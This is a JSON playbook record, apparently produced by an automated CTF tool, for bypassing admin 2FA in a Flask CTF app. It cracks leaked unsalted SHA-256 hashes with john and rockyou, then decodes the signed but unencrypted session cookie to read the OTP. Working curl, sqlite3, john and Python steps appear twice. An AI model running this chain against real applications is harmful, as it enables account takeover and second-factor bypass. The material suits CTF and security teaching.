@@ -1,0 +1,501 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Leaked users table with the admin hash and two_fa flag",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Cracked admin password or another valid login",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Set-Cookie session value and its decoded JSON payload showing the OTP",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Successful 2FA response and the protected page containing the flag",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "The admin password is recovered from the leaked hash",
+      "The session cookie payload contains the OTP in plaintext",
+      "Submitting the OTP changes the session to logged=true",
+      "The protected page returns the flag"
+    ],
+    "artifacts": [
+      "users table",
+      "cracked password",
+      "session cookie payload",
+      "flag page"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "The app uses server-side sessions or encrypted cookies, so the payload is not readable",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "The OTP is stored only server-side",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "The password hash is salted or slow, defeating a rockyou run",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "The OTP expires before submission",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    },
+    {
+      "symptom": "The login sets the session only after 2FA, so no OTP is present in the cookie",
+      "likely_cause": "",
+      "alternative": "",
+      "next_technique": ""
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 5,
+    "max_minutes": 25,
+    "notes": "Hash cracking dominates; the cookie decode is immediate once the login succeeds."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "web-flask-session-otp-2fa-bypass",
+  "technique_id": "TECH-9B4C7000700CF154",
+  "name": "Flask client-side session OTP disclosure — read the 2FA code from the signed cookie",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "authentication_bypass",
+  "platform": "Flask applications using the default client-side session; CTF web challenges with leaked credential databases",
+  "difficulty": "easy",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Flask",
+    "itsdangerous",
+    "client-side sessions",
+    "SQLite",
+    "SHA-256"
+  ],
+  "description": "Flask's default session is a client-side cookie: the data is base64url-encoded and usually zlib-compressed, then signed with SECRET_KEY. Signing provides integrity, not confidentiality. If an application stores a second-factor secret or OTP in session, any user who can obtain the cookie (for example after logging in with a cracked password) can decode the payload and read the OTP without knowing SECRET_KEY. This chain combines a leaked unsalted SHA-256 password database with the cookie disclosure to bypass admin 2FA.",
+  "concept": "Log in as an admin account and complete 2FA by reading the OTP from the client-side Flask session cookie.",
+  "objective": "Log in as an admin account and complete 2FA by reading the OTP from the client-side Flask session cookie.",
+  "prerequisites": [],
+  "indicators": [
+    "Set-Cookie: session=.eJ... (leading dot means zlib-compressed Flask session)",
+    "Source code assigns session['otp_secret'], session['otp'], or similar before redirecting to a 2FA page",
+    "A leaked SQLite/CSV database contains unsalted SHA-256 password hashes",
+    "Admin account has two_fa enabled while other accounts do not",
+    "2FA verification compares request.form['otp'] to session['otp_secret']"
+  ],
+  "flag_method": {
+    "method": "Crack the admin password from the leaked database, log in, decode the client-side Flask session cookie to read the OTP, submit it, and read the admin page.",
+    "location": "Admin dashboard after 2FA; flag is returned by the protected route when session['username'] == 'admin' and session['logged'] == 'true'.",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Flask's default session cookie is signed, not encrypted; the payload is readable without SECRET_KEY.",
+    "A leading '.' in the Flask cookie means the payload is zlib-compressed; base64url-decode the second segment before decompressing.",
+    "Storing an OTP or 2FA secret in a client-side session defeats the second factor.",
+    "Unsalted SHA-256 password hashes fall quickly to rockyou; always check the leaked database before attacking the live app.",
+    "With curl, `-L -X POST` can re-POST on redirect and cause a 400; capture the cookie first or use `--data` without forcing the method.",
+    "The 2FA timestamp check can make a decoded OTP expire quickly; submit it immediately."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-11-30"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated on a live Flask CTF target: the leaked users.db contained an unsalted SHA-256 admin hash, rockyou recovered the password, the login set a zlib-compressed Flask session cookie containing a 4-digit otp_secret, decoding the cookie without SECRET_KEY disclosed the OTP, POSTing it set logged=true, and the admin page returned the flag. No live password or flag is stored here.",
+    "evidence": "Cookie payload decoded to {'logged':'false','otp_secret':'<4 digits>','username':'admin'}; after POST /two_fa the payload became {'logged':'true',...}; GET / rendered the flag in a <p> element.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-11-30T06:03:36.884465+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated on a live Flask CTF target: the leaked users.db contained an unsalted SHA-256 admin hash, rockyou recovered the password, the login set a zlib-compressed Flask session cookie containing a 4-digit otp_secret, decoding the cookie without SECRET_KEY disclosed the OTP, POSTing it set logged=true, and the admin page returned the flag. No live password or flag is stored here. Cookie payload decoded to {'logged':'false','otp_secret':'<4 digits>','username':'admin'}; after POST /two_fa the payload became {'logged':'true',...}; GET / rendered the flag in a <p> element.",
+  "when": {
+    "signals": [
+      "Flask login/2FA flow with session-stored OTP",
+      "Leaked password hashes available offline",
+      "Session cookie payload visible in Set-Cookie",
+      "No server-side session store or encrypted cookie"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "inspect-source",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Find where the OTP is stored",
+      "action": "Read the Flask source. Look for session assignments around login and 2FA. If the OTP or its secret is placed in session before the 2FA redirect, the value is client-side. Note the OTP lifetime and the exact form field name.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "grep -nE \"session\\[|two_fa|otp|2fa\" app.py",
+      "commands": [
+        {
+          "shell": "grep -nE \"session\\[|two_fa|otp|2fa\" app.py",
+          "description": "",
+          "expected": "session['otp_secret'] = ... and a /two_fa handler that compares the submitted OTP to that session value."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "session['otp_secret'] = ... and a /two_fa handler that compares the submitted OTP to that session value.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the OTP is stored server-side (database/cache), this technique does not apply; look for OTP reuse, race conditions, or response leakage instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "crack-hashes",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Crack the leaked unsalted SHA-256 hashes",
+      "action": "Dump the leaked users table and identify the admin hash. Unsalted SHA-256 is fast to test with rockyou. Use john or hashcat, then try the recovered password on the live login.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "sqlite3 users.db 'SELECT username,password,two_fa FROM users;'; john --format=raw-sha256 --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt; john --show --format=raw-sha256 hashes.txt",
+      "commands": [
+        {
+          "shell": "sqlite3 users.db 'SELECT username,password,two_fa FROM users;'; john --format=raw-sha256 --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt; john --show --format=raw-sha256 hashes.txt",
+          "description": "",
+          "expected": "The admin password is recovered from rockyou or a small rule set."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The admin password is recovered from rockyou or a small rule set.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use hashcat -m 1400 with rules; if the hash is salted, identify the format and adapt. If cracking fails, look for default/leaked credentials elsewhere.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "login-and-capture",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Log in and capture the 2FA session cookie",
+      "action": "POST the admin credentials to /login and keep the cookie jar. A successful password check with two_fa enabled redirects to /two_fa and sets a session cookie containing the OTP metadata. Do not follow the redirect with a POST body; capture the cookie first.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "curl -sS -c jar -b jar -X POST 'http://TARGET/login' --data 'username=admin&password=...' -D headers.txt -o /dev/null; grep -i '^set-cookie' headers.txt",
+      "commands": [
+        {
+          "shell": "curl -sS -c jar -b jar -X POST 'http://TARGET/login' --data 'username=admin&password=...' -D headers.txt -o /dev/null; grep -i '^set-cookie' headers.txt",
+          "description": "",
+          "expected": "HTTP 302 to /two_fa and a session cookie beginning with '.eJ' (compressed Flask session)."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "HTTP 302 to /two_fa and a session cookie beginning with '.eJ' (compressed Flask session).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the cookie is absent, the login failed or the app uses server-side sessions. Check the response body/flash message.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "decode-session",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Decode the cookie payload without SECRET_KEY",
+      "action": "Split the cookie on '.', take the payload segment (the second segment when the cookie starts with a dot), base64url-decode it, and zlib-decompress if needed. The result is JSON; read the OTP field. The signature is irrelevant for reading.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "import base64, zlib, json, re\ncookie = open('jar').read()\nvalue = re.search(r'session\\s+(\\S+)', cookie).group(1)\nparts = value.split('.')\nsegment = parts[1] if len(parts) > 3 else parts[0].lstrip('.')\nraw = base64.urlsafe_b64decode(segment + '=' * (-len(segment) % 4))\ntry:\n    payload = zlib.decompress(raw)\nexcept zlib.error:\n    payload = raw\nsession = json.loads(payload)\nprint(session)\notp = session.get('otp_secret') or session.get('otp')\nprint('OTP:', otp)",
+      "language": "python",
+      "tool": "",
+      "expected": "JSON such as {'logged':'false','otp_secret':'1234','username':'admin'} and the 4-digit OTP.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If decompression fails, try raw base64 JSON (uncompressed sessions); if the cookie has only one segment, it may be an encrypted session and this technique does not apply.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "submit-otp",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Submit the disclosed OTP and read the flag",
+      "action": "POST the OTP to the 2FA endpoint with the same cookie jar, follow the redirect, then GET the protected page. Keep the request within the OTP lifetime (often 120 seconds).",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "curl -sS -c jar -b jar -L 'http://TARGET/two_fa' --data 'otp=OTP' -o home.html; grep -oE '[A-Za-z0-9_]+\\{[^}]+\\}' home.html",
+      "commands": [
+        {
+          "shell": "curl -sS -c jar -b jar -L 'http://TARGET/two_fa' --data 'otp=OTP' -o home.html; grep -oE '[A-Za-z0-9_]+\\{[^}]+\\}' home.html",
+          "description": "",
+          "expected": "The 2FA check succeeds, the session gains logged=true, and the protected page renders the flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The 2FA check succeeds, the session gains logged=true, and the protected page renders the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the OTP expired, log in again to mint a fresh one; if the field name differs, inspect the 2FA form. Avoid `curl -L -X POST` because the redirect may re-POST to the wrong endpoint.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "inspect-source",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Find where the OTP is stored",
+      "action": "Read the Flask source. Look for session assignments around login and 2FA. If the OTP or its secret is placed in session before the 2FA redirect, the value is client-side. Note the OTP lifetime and the exact form field name.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "grep -nE \"session\\[|two_fa|otp|2fa\" app.py",
+      "commands": [
+        {
+          "shell": "grep -nE \"session\\[|two_fa|otp|2fa\" app.py",
+          "description": "",
+          "expected": "session['otp_secret'] = ... and a /two_fa handler that compares the submitted OTP to that session value."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "session['otp_secret'] = ... and a /two_fa handler that compares the submitted OTP to that session value.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the OTP is stored server-side (database/cache), this technique does not apply; look for OTP reuse, race conditions, or response leakage instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "crack-hashes",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Crack the leaked unsalted SHA-256 hashes",
+      "action": "Dump the leaked users table and identify the admin hash. Unsalted SHA-256 is fast to test with rockyou. Use john or hashcat, then try the recovered password on the live login.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "sqlite3 users.db 'SELECT username,password,two_fa FROM users;'; john --format=raw-sha256 --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt; john --show --format=raw-sha256 hashes.txt",
+      "commands": [
+        {
+          "shell": "sqlite3 users.db 'SELECT username,password,two_fa FROM users;'; john --format=raw-sha256 --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt; john --show --format=raw-sha256 hashes.txt",
+          "description": "",
+          "expected": "The admin password is recovered from rockyou or a small rule set."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The admin password is recovered from rockyou or a small rule set.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use hashcat -m 1400 with rules; if the hash is salted, identify the format and adapt. If cracking fails, look for default/leaked credentials elsewhere.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "login-and-capture",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Log in and capture the 2FA session cookie",
+      "action": "POST the admin credentials to /login and keep the cookie jar. A successful password check with two_fa enabled redirects to /two_fa and sets a session cookie containing the OTP metadata. Do not follow the redirect with a POST body; capture the cookie first.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "curl -sS -c jar -b jar -X POST 'http://TARGET/login' --data 'username=admin&password=...' -D headers.txt -o /dev/null; grep -i '^set-cookie' headers.txt",
+      "commands": [
+        {
+          "shell": "curl -sS -c jar -b jar -X POST 'http://TARGET/login' --data 'username=admin&password=...' -D headers.txt -o /dev/null; grep -i '^set-cookie' headers.txt",
+          "description": "",
+          "expected": "HTTP 302 to /two_fa and a session cookie beginning with '.eJ' (compressed Flask session)."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "HTTP 302 to /two_fa and a session cookie beginning with '.eJ' (compressed Flask session).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the cookie is absent, the login failed or the app uses server-side sessions. Check the response body/flash message.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "decode-session",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Decode the cookie payload without SECRET_KEY",
+      "action": "Split the cookie on '.', take the payload segment (the second segment when the cookie starts with a dot), base64url-decode it, and zlib-decompress if needed. The result is JSON; read the OTP field. The signature is irrelevant for reading.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "import base64, zlib, json, re\ncookie = open('jar').read()\nvalue = re.search(r'session\\s+(\\S+)', cookie).group(1)\nparts = value.split('.')\nsegment = parts[1] if len(parts) > 3 else parts[0].lstrip('.')\nraw = base64.urlsafe_b64decode(segment + '=' * (-len(segment) % 4))\ntry:\n    payload = zlib.decompress(raw)\nexcept zlib.error:\n    payload = raw\nsession = json.loads(payload)\nprint(session)\notp = session.get('otp_secret') or session.get('otp')\nprint('OTP:', otp)",
+      "language": "python",
+      "tool": "",
+      "expected": "JSON such as {'logged':'false','otp_secret':'1234','username':'admin'} and the 4-digit OTP.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If decompression fails, try raw base64 JSON (uncompressed sessions); if the cookie has only one segment, it may be an encrypted session and this technique does not apply.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "submit-otp",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Submit the disclosed OTP and read the flag",
+      "action": "POST the OTP to the 2FA endpoint with the same cookie jar, follow the redirect, then GET the protected page. Keep the request within the OTP lifetime (often 120 seconds).",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "curl -sS -c jar -b jar -L 'http://TARGET/two_fa' --data 'otp=OTP' -o home.html; grep -oE '[A-Za-z0-9_]+\\{[^}]+\\}' home.html",
+      "commands": [
+        {
+          "shell": "curl -sS -c jar -b jar -L 'http://TARGET/two_fa' --data 'otp=OTP' -o home.html; grep -oE '[A-Za-z0-9_]+\\{[^}]+\\}' home.html",
+          "description": "",
+          "expected": "The 2FA check succeeds, the session gains logged=true, and the protected page renders the flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The 2FA check succeeds, the session gains logged=true, and the protected page renders the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the OTP expired, log in again to mint a fresh one; if the field name differs, inspect the 2FA form. Avoid `curl -L -X POST` because the redirect may re-POST to the wrong endpoint.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python3",
+    "requests",
+    "curl",
+    "sqlite3",
+    "john",
+    "hashcat",
+    "flask-unsign"
+  ],
+  "playbook_type": "technique",
+  "success_count": 3,
+  "failure_count": 0,
+  "pending_review": [
+    {
+      "kind": "secret_redaction",
+      "fields": [
+        "steps[3].command"
+      ],
+      "action": "review_and_move_to_challenge_context",
+      "at": "2026-11-30T06:03:36.885029+00:00"
+    }
+  ],
+  "created_at": "2026-11-30T06:03:36.885054+00:00",
+  "updated_at": "2026-11-30T06:04:02.618915+00:00"
+}
